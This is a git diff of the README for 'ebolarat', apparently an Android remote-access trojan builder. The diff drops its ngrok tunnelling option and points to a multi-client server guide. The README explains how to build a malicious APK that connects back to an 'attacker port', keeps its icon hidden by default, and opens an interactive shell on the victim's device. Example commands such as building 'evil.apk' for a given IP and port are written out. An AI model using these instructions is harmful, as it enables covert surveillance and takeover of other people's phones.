@@ -53,19 +53,11 @@ You must run Git bash with administrator privileges.
 
 ### Available Modes
 * `--build` - for building the android apk 
-* `--ngrok` - for using ngrok tunnel (over the internet)
 * `--shell` - getting an interactive shell of the device
 
-### `build` mode
+See [MULTICLIENT.md](MULTICLIENT.md) for the multi-client server usage, authentication and VPS deployment.
 
-```
-Usage:
-  python3 ebolarat.py --build --ngrok [flags]
-  Flags:
-    -p, --port              Attacker port number (optional by default its set to 8000)
-    -o, --output            Name for the apk file (optional by default its set to "karma.apk")
-    -icon, --icon           Visible icon after installing apk (by default set to hidden)
-```
+### `build` mode
 
 ```
 Usage:
@@ -117,9 +109,6 @@ In the sh shell there are some sub commands
 
 ## Examples
 
-* To build the apk using ngrok which will also set the listner:
-```python3 ebolarat.py --build --ngrok -o evil.apk```
-
 * To build the apk using desired ip and port:
 ```python3 ebolarat.py --build -i 192.169.x.x -p 8000 -o evil.apk```
 
@@ -143,7 +132,6 @@ In the sh shell there are some sub commands
 [![rayep](https://avatars.githubusercontent.com/u/40718616?v=4&s=60)](https://github.com/rayep)
 
 ## TODO
-* ~~Ngrok support~~
 * Set up multi client
 * Add screenshot command
 
